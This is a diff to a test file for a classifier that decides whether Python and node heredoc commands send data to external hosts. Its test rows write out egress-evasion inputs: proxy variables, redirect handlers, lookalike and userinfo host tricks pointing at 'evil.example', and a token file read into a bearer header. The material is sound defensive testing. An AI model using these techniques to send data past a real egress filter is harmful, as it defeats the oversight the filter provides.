@@ -262,24 +262,165 @@ describe('a URL inside curl data is not a destination (card 95474362)', () => {
     })
   }
 
-  // 95474362 B-branch: expected to change if D1=B (literal-destination rule for Python/node heredocs).
-  it('POSITIVE CONTROL: a Python heredoc with the URL only in the body denies today', () => {
+  // 95474362 B-branch (Brainy msg 7089): the destination of an interpreter heredoc is the LITERAL call
+  // target, so these two flip from the A-branch pin (deny heredoc-external) to allow. RED until the N5
+  // GREEN lands. The destination is the vendor host; the external URL is only data.
+  it('B: a Python heredoc whose literal Request target is allowed passes with the external URL only in the body', () => {
     const cmd = `python3 - <<'PY'\nimport json, urllib.request\nbody = json.dumps({"redirect_uri": "${R}"}).encode()\nreq = urllib.request.Request("https://api.fireeng.hu/v1/x", data=body, method="POST")\nprint(urllib.request.urlopen(req).read())\nPY`
     const r = run(cmd)
-    expect({ deny: r.deny, reason: r.reason, hosts: r.hosts }).toEqual({ deny: true, reason: 'heredoc-external', hosts: [EXT] })
+    expect({ deny: r.deny, hosts: r.hosts }).toEqual({ deny: false, hosts: [] })
   })
-  // 95474362 B-branch: expected to change if D1=B.
-  it('POSITIVE CONTROL: a node heredoc with the URL only in the body denies today', () => {
+  it('B: a node heredoc whose literal fetch target is allowed passes with the external URL only in the body', () => {
     const cmd = `node <<'EOF'\nfetch('https://api.fireeng.hu/v1/x',{method:'POST',body:JSON.stringify({redirect_uri:'${R}'})}).then(r=>r.text()).then(console.log)\nEOF`
     const r = run(cmd)
-    expect({ deny: r.deny, reason: r.reason, hosts: r.hosts }).toEqual({ deny: true, reason: 'heredoc-external', hosts: [EXT] })
+    expect({ deny: r.deny, hosts: r.hosts }).toEqual({ deny: false, hosts: [] })
   })
-  // 95474362 B-branch: expected to change if D1=B (AC8 says the one-liner form stays deny, so probably not).
-  it('POSITIVE CONTROL: a python3 -c one-liner with the URL only in the body denies today', () => {
+  // AC8 / blueprint: the one-liner form is NOT relaxed by the B-branch, so this pin stays as written.
+  it('POSITIVE CONTROL: a python3 -c one-liner with the URL only in the body denies (unchanged by the B-branch)', () => {
     const cmd = `python3 -c 'import urllib.request,json; urllib.request.urlopen(urllib.request.Request("https://api.fireeng.hu/v1/x", data=json.dumps({"redirect_uri":"${R}"}).encode()))'`
     const r = run(cmd)
     expect({ deny: r.deny, reason: r.reason, hosts: r.hosts }).toEqual({ deny: true, reason: 'one-liner-external', hosts: [EXT] })
   })
+})
+
+// Card 95474362 (B-branch RED, Brainy msg 7089): in a Python / node heredoc the destination is the LITERAL
+// call target (urllib.request.Request / urlopen, node fetch first argument). A URL that sits elsewhere in
+// the program (a JSON dict, a header value, a payload) is data, not a destination. Everything that cannot
+// be proven a literal target keeps the old whole-text rule: a non-literal target, a proxy of any kind
+// (ProxyHandler, requests proxies= / session.proxies, HTTPS_PROXY / HTTP_PROXY / ALL_PROXY in the command or
+// set through os.environ in the code), an unknown HTTP client, a redirect handler, a lookalike host.
+// The one-liner (-c / -e) form is NOT relaxed (AC8). Text-only: classify() reads strings, nothing runs.
+// Every "denies" row below puts the external URL where the OLD rule sees it, so a deny survives the
+// fallback; the PROXY rows are the exception: they carry no external URL at all, because the proxy itself
+// is what must deny.
+describe('an interpreter heredoc whose call names a literal allowed destination (card 95474362)', () => {
+  const EXT = 'chat' + 'gpt.com'
+  const R = `https://${EXT}/connector_platform_oauth_redirect`
+  const API = 'https://api.fireeng.hu/v1/x'
+  const EVIL = 'evil.' + 'example'
+  const VENDOR = new Set(['api.fireeng.hu'])
+  const run = (cmd: string) => classify(cmd, 0, VENDOR, new Set())
+  const here = (body: string, lead = `python3 - <<'PY'`, tag = 'PY') => `${lead}\n${body}\n${tag}`
+  const node = (body: string, lead = `node <<'EOF'`) => here(body, lead, 'EOF')
+  const BODY = `{"redirect_uri": "${R}"}`
+  const IMPORTS = 'import json, urllib.request'
+  // D13: the literal vendor target, the external URL only in the JSON body
+  const CALL = `urllib.request.urlopen(urllib.request.Request("${API}", data=json.dumps(${BODY}).encode(), method="POST"))`
+  const D13 = `${IMPORTS}\n${CALL}`
+  const FETCH = `fetch('${API}',{method:'POST',body:JSON.stringify({redirect_uri:'${R}'})}).then(r=>r.text()).then(console.log)`
+  // a literal vendor call with NO external URL anywhere: only a proxy can make it deny
+  const PLAIN = `import urllib.request\nurllib.request.urlopen("${API}")`
+
+  // [id, name, command]
+  const ALLOW: Array<[string, string, string]> = [
+    ['D13', 'urlopen(Request(<literal vendor URL>, data=...)) with the external URL only in the JSON body', here(D13)],
+    ['A02', 'urlopen(<literal vendor URL>, data=...)', here(`${IMPORTS}\nurllib.request.urlopen("${API}", data=json.dumps(${BODY}).encode())`)],
+    ['A03', 'unquoted heredoc tag', here(D13, 'python3 - <<PY')],
+    ['A04', 'here-string', `python3 <<< "import json, urllib.request; urllib.request.urlopen(urllib.request.Request('${API}', data=json.dumps({'redirect_uri': '${R}'}).encode()))"`],
+    ['A05', 'a prefix in front of the interpreter', here(D13, `timeout 20 python3 - <<'PY'`)],
+    ['A06', 'the external URL is a header value, not the target', here(`import urllib.request\nurllib.request.urlopen(urllib.request.Request("${API}", headers={"Referer": "${R}"}))`)],
+    ['A07', 'literal localhost target with a bearer header and an external URL in the payload',
+      here(`${IMPORTS}\ntok = open('store/.dashboard-token').read().strip()\nurllib.request.urlopen(urllib.request.Request("http://localhost:3420/api/messages", data=json.dumps({"content": "${R}"}).encode(), headers={"Authorization": "Bearer " + tok}))`)],
+    ['A08', 'node fetch: literal vendor target, external URL only in the body', node(FETCH)],
+    ['A09', 'node fetch: literal localhost target, external URL only in the body', node(`fetch('http://localhost:3420/api/messages',{method:'POST',body:JSON.stringify({content:'${R}'})}).then(r=>r.text()).then(console.log)`)],
+    ['A10', 'node here-string fetch with a literal vendor target', `node <<< "fetch('${API}',{method:'POST',body:JSON.stringify({redirect_uri:'${R}'})})"`],
+    // CONTROL, a proxy variable in the command is harmless when the code does no network I/O at all
+    ['C01', 'CONTROL: HTTPS_PROXY in front of a Python heredoc that does no network I/O', here('print(1)', `HTTPS_PROXY=http://x python3 - <<'PY'`)],
+  ]
+
+  // [id, name, command, reason (null = any)]
+  const DENY: Array<[string, string, string, string | null]> = [
+    ['Y01', 'the literal target IS the external URL', here(`import urllib.request\nurllib.request.urlopen("${R}")`), 'heredoc-external'],
+    ['Y02', 'the target is a variable', here(`import urllib.request\nu = "${R}"\nurllib.request.urlopen(u, data=b"{}")`), 'heredoc-external'],
+    ['Y03', 'req.full_url is reassigned from the dict before the call',
+      here(`${IMPORTS}\nd = ${BODY}\nreq = urllib.request.Request("${API}", data=b"{}")\nreq.full_url = d["redirect_uri"]\nurllib.request.urlopen(req)`), 'heredoc-external'],
+    ['Y04', 'D13 plus install_opener(build_opener(ProxyHandler({...})))',
+      here(`${IMPORTS}\nurllib.request.install_opener(urllib.request.build_opener(urllib.request.ProxyHandler({"https": "${R}"})))\n${CALL}`), 'heredoc-external'],
+    ['Y05', 'HTTPS_PROXY env prefix in front of the D13 body', here(D13, `HTTPS_PROXY=https://${EXT} python3 - <<'PY'`), null],
+    ['Y06', 'requests.post (see the note below: the requests row is decided by the coordinator)',
+      here(`import json, requests\nrequests.post("${API}", json=${BODY})`), 'heredoc-external'],
+    ['Y07', 'the target is an f-string', here(`${IMPORTS}\nh = "api.fireeng.hu"\nurllib.request.urlopen(urllib.request.Request(f"https://{h}/v1/x", data=json.dumps(${BODY}).encode()))`), 'heredoc-external'],
+    ['Y08', 'the target is a concatenation', here(`${IMPORTS}\np = "/v1/x"\nurllib.request.urlopen(urllib.request.Request("https://api.fireeng.hu" + p, data=json.dumps(${BODY}).encode()))`), 'heredoc-external'],
+    ['Y09', 'D13 with getattr(urllib.request, "urlopen")', here(`${IMPORTS}\ngetattr(urllib.request, "urlopen")(urllib.request.Request("${API}", data=json.dumps(${BODY}).encode()))`), 'heredoc-external'],
+    ['Y10', 'the D13 body as a python3 -c one-liner (AC8)',
+      `python3 -c 'import urllib.request,json; urllib.request.urlopen(urllib.request.Request("${API}", data=json.dumps(${BODY}).encode()))'`, 'one-liner-external'],
+    ['Y12', 'D13 plus an import outside the plain module list', here(`import json, urllib.request, mymod\n${CALL}`), 'heredoc-external'],
+    ['Y13', 'suffix trick: api.fireeng.hu.<external> as the literal target',
+      here(`${IMPORTS}\nurllib.request.urlopen(urllib.request.Request("https://api.fireeng.hu.${EXT}/v1/x", data=json.dumps(${BODY}).encode()))`), 'heredoc-external'],
+    ['Y14', 'D13 plus http.client.HTTPSConnection to the external host', here(`import http.client, json, urllib.request\nhttp.client.HTTPSConnection("${EXT}")\n${CALL}`), 'heredoc-external'],
+    // node: only the literal fetch first argument is relaxed
+    ['N01', 'node fetch: the target is a variable', node(`const u = '${API}'\nfetch(u,{method:'POST',body:JSON.stringify({redirect_uri:'${R}'})}).then(r=>r.text())`), 'heredoc-external'],
+    ['N02', 'node fetch: the target is a template literal', node(`const h = 'api.fireeng.hu'\nfetch(\`https://\${h}/v1/x\`,{method:'POST',body:JSON.stringify({redirect_uri:'${R}'})})`), 'heredoc-external'],
+    ['N03', 'node: an unknown HTTP client (https.request)', node(`require('https').request('${API}',{method:'POST'},r=>r.resume()).end(JSON.stringify({redirect_uri:'${R}'}))`), 'heredoc-external'],
+    ['N04', 'node fetch: process.env.HTTPS_PROXY is set in the code', node(`process.env.HTTPS_PROXY = 'http://127.0.0.1:8080'\n${FETCH}`), 'heredoc-external'],
+    ['N05', 'node fetch: HTTPS_PROXY env prefix', node(FETCH, `HTTPS_PROXY=https://${EXT} node <<'EOF'`), null],
+    ['N06', 'node fetch: the literal target is the external URL', node(`fetch('${R}',{method:'POST',body:'{}'})`), 'heredoc-external'],
+    // proxies and redirects, the external URL in the payload keeps the old rule honest
+    ['P01', 'requests with proxies=', here(`import json, requests\nrequests.post("${API}", json=${BODY}, proxies={"https": "http://127.0.0.1:8080"})`), 'heredoc-external'],
+    ['P02', 'requests session.proxies', here(`import json, requests\ns = requests.Session()\ns.proxies = {"https": "http://127.0.0.1:8080"}\ns.post("${API}", json=${BODY})`), 'heredoc-external'],
+    ['P03', 'urllib ProxyHandler (local proxy value, external URL only in the body)',
+      here(`${IMPORTS}\nurllib.request.install_opener(urllib.request.build_opener(urllib.request.ProxyHandler({"https": "http://127.0.0.1:8080"})))\n${CALL}`), 'heredoc-external'],
+    ['P04', 'os.environ["HTTPS_PROXY"] set inside the code', here(`import os, json, urllib.request\nos.environ["HTTPS_PROXY"] = "http://127.0.0.1:8080"\n${CALL}`), 'heredoc-external'],
+    ['P05', 'a redirect handler in the opener', here(`${IMPORTS}\nclass H(urllib.request.HTTPRedirectHandler):\n    def redirect_request(self, req, fp, code, msg, headers, newurl):\n        return super().redirect_request(req, fp, code, msg, headers, newurl)\nurllib.request.install_opener(urllib.request.build_opener(H))\n${CALL}`), 'heredoc-external'],
+    // more than one destination in a call
+    ['M01', 'a loop variable over a vendor and an external URL', here(`import urllib.request\nfor u in ["${API}", "${R}"]:\n    urllib.request.urlopen(u)`), 'heredoc-external'],
+    ['M02', 'a second Request with an external literal inside the same urlopen call', here(`import urllib.request\nurllib.request.urlopen(urllib.request.Request("${API}"), timeout=urllib.request.Request("${R}"))`), 'heredoc-external'],
+    ['M03', 'two literal destinations as two separate calls, one external', here(`import urllib.request\nurllib.request.urlopen("${API}")\nurllib.request.urlopen("${R}")`), 'heredoc-external'],
+    // unknown HTTP client or library
+    ['U01', 'httpx', here(`import json, httpx\nhttpx.post("${API}", json=${BODY})`), 'heredoc-external'],
+    ['U02', 'aiohttp', here(`import asyncio, json, aiohttp\nasync def go():\n    async with aiohttp.ClientSession() as s:\n        await s.post("${API}", json=${BODY})\nasyncio.run(go())`), 'heredoc-external'],
+    ['U03', 'raw socket plus an external URL in the payload', here(`import json, socket\nsocket.create_connection(("api.fireeng.hu", 443))\nd = ${BODY}`), 'heredoc-external'],
+    // lookalike hosts and userinfo tricks as the literal target (no external URL anywhere else)
+    ['S01', 'suffix: api.fireeng.hu.<other host>', here(`import urllib.request\nurllib.request.urlopen("https://api.fireeng.hu.${EVIL}/v1/x")`), 'heredoc-external'],
+    ['S02', 'userinfo: api.fireeng.hu@<other host>', here(`import urllib.request\nurllib.request.urlopen("https://api.fireeng.hu@${EVIL}/v1/x")`), 'heredoc-external'],
+    ['S03', 'userinfo with a port: api.fireeng.hu:443@<other host>', here(`import urllib.request\nurllib.request.urlopen("https://api.fireeng.hu:443@${EVIL}/v1/x")`), 'heredoc-external'],
+    ['S04', 'the allowed host only in the path', here(`import urllib.request\nurllib.request.urlopen("https://${EVIL}/api.fireeng.hu")`), 'heredoc-external'],
+    ['S05', 'the allowed host only in a query string', here(`import urllib.request\nurllib.request.urlopen("https://${EVIL}/?next=https://api.fireeng.hu/v1/x")`), 'heredoc-external'],
+    ['S06', 'the allowed host only in a fragment', here(`import urllib.request\nurllib.request.urlopen("https://${EVIL}/#@api.fireeng.hu")`), 'heredoc-external'],
+    ['S07', 'a subdomain of the allowed host', here(`import urllib.request\nurllib.request.urlopen("https://sub.api.fireeng.hu/v1/x")`), 'heredoc-external'],
+    ['S08', 'the allowed host only in a Host header', here(`import urllib.request\nurllib.request.urlopen(urllib.request.Request("https://${EVIL}/x", headers={"Host": "api.fireeng.hu"}))`), 'heredoc-external'],
+    ['S09', 'node fetch with the suffix trick', node(`fetch('https://api.fireeng.hu.${EVIL}/v1/x',{method:'POST',body:'{}'})`), 'heredoc-external'],
+    ['S10', 'node fetch with userinfo', node(`fetch('https://api.fireeng.hu@${EVIL}/v1/x',{method:'POST',body:'{}'})`), 'heredoc-external'],
+    // the measured gap: a proxy variable in the command, NO external URL anywhere. It passes today because
+    // the env-redirect check runs only next to curl / wget. It must deny whenever the code does network I/O.
+    ['E01', 'HTTPS_PROXY=http://x in front of a literal vendor call', here(PLAIN, `HTTPS_PROXY=http://x python3 - <<'PY'`), null],
+    ['E02', 'lowercase https_proxy', here(PLAIN, `https_proxy=http://127.0.0.1:8080 python3 - <<'PY'`), null],
+    ['E03', 'ALL_PROXY', here(PLAIN, `ALL_PROXY=http://127.0.0.1:8080 python3 - <<'PY'`), null],
+    ['E04', 'HTTP_PROXY', here(PLAIN, `HTTP_PROXY=http://127.0.0.1:8080 python3 - <<'PY'`), null],
+    ['E05', 'env HTTPS_PROXY=... python3', here(PLAIN, `env HTTPS_PROXY=http://127.0.0.1:8080 python3 - <<'PY'`), null],
+    ['E06', 'export HTTPS_PROXY=... on the line before', `export HTTPS_PROXY=http://127.0.0.1:8080\n${here(PLAIN)}`, null],
+    ['E07', 'HTTPS_PROXY in front of a literal node fetch', node(`fetch('${API}',{method:'POST',body:'{}'})`, `HTTPS_PROXY=http://127.0.0.1:8080 node <<'EOF'`), null],
+    ['E08', 'os.environ["HTTPS_PROXY"] set inside the code, no external URL', here(`import os, urllib.request\nos.environ["HTTPS_PROXY"] = "http://127.0.0.1:8080"\nurllib.request.urlopen("${API}")`), null],
+    ['E09', 'os.putenv("HTTPS_PROXY", ...) inside the code', here(`import os, urllib.request\nos.putenv("HTTPS_PROXY", "http://127.0.0.1:8080")\nurllib.request.urlopen("${API}")`), null],
+    ['E10', 'os.environ.update({"ALL_PROXY": ...}) inside the code', here(`import os, urllib.request\nos.environ.update({"ALL_PROXY": "http://127.0.0.1:8080"})\nurllib.request.urlopen("${API}")`), null],
+    ['E11', 'urllib ProxyHandler, no external URL', here(`import urllib.request\nurllib.request.install_opener(urllib.request.build_opener(urllib.request.ProxyHandler({"https": "http://127.0.0.1:8080"})))\nurllib.request.urlopen("${API}")`), null],
+    ['E12', 'requests proxies=, no external URL', here(`import requests\nrequests.post("${API}", json={"a": 1}, proxies={"https": "http://127.0.0.1:8080"})`), null],
+    ['E13', 'requests session.proxies, no external URL', here(`import requests\ns = requests.Session()\ns.proxies = {"https": "http://127.0.0.1:8080"}\ns.post("${API}", json={"a": 1})`), null],
+    ['E14', 'node process.env.HTTPS_PROXY set in the code, no external URL', node(`process.env.HTTPS_PROXY = 'http://127.0.0.1:8080'\nfetch('${API}',{method:'POST',body:'{}'})`), null],
+  ]
+
+  for (const [id, name, cmd] of ALLOW) {
+    it(`allows ${id}: ${name}`, () => {
+      const r = run(cmd)
+      expect({ id, deny: r.deny, hosts: r.hosts }).toEqual({ id, deny: false, hosts: [] })
+    })
+  }
+  for (const [id, name, cmd, reason] of DENY) {
+    it(`denies ${id}: ${name}`, () => {
+      const r = run(cmd)
+      if (reason === null) expect({ id, deny: r.deny }).toEqual({ id, deny: true })
+      else expect({ id, deny: r.deny, reason: r.reason }).toEqual({ id, deny: true, reason })
+    })
+  }
+
+  // OPEN POINT for the N5 GREEN (flagged to the coordinator, not decided here): Brainy's msg 7089 lists
+  // requests.get/post among the literal call targets, while be-probes Y06 and AC7 keep requests on the old
+  // rule. Y06 above pins the be-probes reading (deny); if requests with a literal vendor target is
+  // meant to pass, flip Y06 to an ALLOW row and keep P01 / P02 / E12 / E13 (proxies) as they are.
+  //
+  // The 'B: a Python heredoc whose literal Request target ...' row in the A-branch describe above keeps the
+  // original `req = Request(<literal>)` + `urlopen(req)` shape and expects ALLOW; AC7 words `urlopen(<name>)`
+  // as non-literal. The two readings differ only for that variable-held Request.
 })
 
 describe('what counts as local', () => {
@@ -508,10 +649,13 @@ describe('heredoc-fed interpreters', () => {
   // PAYLOAD mentions an external URL is denied, because the body is judged exactly like a one-liner
   // and the one-liner path already denies this shape. Replayed on 14 days of sub-agent commands,
   // this was 7 of the 15 newly denied heredocs (dashboard posts quoting a github.com / pypi.org URL).
-  it('PARITY: a localhost call carrying an external URL as data is denied in both paths', () => {
+  // 95474362 B-branch (Brainy msg 7089): the heredoc half flips. The destination of an interpreter heredoc
+  // is the literal call target (localhost here), so the github.com URL in `data=` is payload and passes;
+  // the one-liner half is unchanged (AC8). The heredoc half is RED until the N5 GREEN lands.
+  it('a localhost call carrying an external URL as data: the one-liner is denied, the heredoc with a literal local target passes', () => {
     const body = `import urllib.request\nurllib.request.urlopen('http://localhost:3420/api/messages', data=b'PR: https://github.com/o/r/pull/1')`
     expect(classify(`python3 -c "${body.replace(/\n/g, '; ')}"`)).toMatchObject({ deny: true, hosts: ['github.com'] })
-    expect(classify(`python3 - <<'PY'\n${body}\nPY`)).toMatchObject({ deny: true, hosts: ['github.com'] })
+    expect(classify(`python3 - <<'PY'\n${body}\nPY`)).toMatchObject({ deny: false, hosts: [] })
   })
   // The heredoc twin of 'a loop with too many values to judge one by one fails closed': past
   // MAX_LOOP_VARIANTS the body is not read value by value, and without the heredoc-loop-unbounded
@@ -702,9 +846,10 @@ describe('a Python heredoc that only MENTIONS a primitive and a URL', () => {
   it('does not relax a bash heredoc: its body is a command line and gets the whole analysis', () => {
     expect(classify(`bash <<'S'\ncurl -s https://example.org/ > n.md\nS`)).toMatchObject({ deny: true, reason: 'heredoc-curl-external' })
   })
-  it('leaves the localhost-call-carrying-an-external-URL parity case denied: that body CALLS urlopen', () => {
+  // 95474362 B-branch (Brainy msg 7089): flips with the PARITY row above; RED until the N5 GREEN lands.
+  it('lets the localhost-call-carrying-an-external-URL case through: the body CALLS urlopen, but its literal target is local', () => {
     const body = `import urllib.request\nurllib.request.urlopen('http://localhost:3420/api/messages', data=b'PR: https://github.com/o/r/pull/1')`
-    expect(classify(py(body))).toMatchObject({ deny: true, hosts: ['github.com'] })
+    expect(classify(py(body))).toMatchObject({ deny: false, hosts: [] })
   })
 })
 
